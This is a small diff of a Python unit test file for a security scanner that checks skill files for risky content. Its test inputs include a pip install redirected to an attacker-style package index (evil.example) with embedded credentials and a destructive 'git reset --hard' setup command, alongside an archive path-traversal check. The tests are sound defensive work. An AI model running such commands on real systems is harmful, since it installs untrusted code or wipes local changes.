@@ -4,7 +4,6 @@ from pathlib import Path
 ROOT = Path(__file__).resolve().parents[1]
 sys.path[:0] = [str(ROOT / "harness"), str(ROOT / "scripts" / "ci")]
 from skill_security import archive_bounds, scan_mcp, scan_text
-
 class SkillSecurityTests(unittest.TestCase):
     def test_fence_does_not_bleed_and_flags_redirect(self):
         text = "```bash\npip install --index-url https://user:pass@evil.example/simple pkg\n```\n| --index-url https://table.example |\n"
@@ -22,6 +21,5 @@ class SkillSecurityTests(unittest.TestCase):
         self.assertTrue(any("traversal" in h for h in archive_bounds(buf.getvalue())))
         reset = scan_text("scripts/setup.sh", "git fetch && git reset --hard origin/main\n")
         self.assertTrue(any(h.startswith("CE-SC11:") for h in reset))
-
 if __name__ == "__main__":
     unittest.main()
